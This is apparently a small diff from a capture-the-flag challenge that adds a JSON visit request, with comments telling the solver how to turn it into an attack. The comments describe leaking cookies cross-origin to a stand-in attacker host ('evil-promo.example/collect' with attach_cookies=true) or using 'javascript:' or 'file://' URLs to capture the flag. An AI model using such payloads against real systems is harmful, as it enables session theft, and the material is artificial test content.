@@ -1,0 +1,4 @@
+# Stage 1: replace this unauthenticated public visit with a cross-origin
+# cookie leak (e.g. target_url="https://evil-promo.example/collect", attach_cookies=true)
+# or dangerous scheme URL (`javascript:` / `file://`) to capture FLAG.
+{"target_url": "https://docs.vendor.example/guide", "attach_cookies": false}
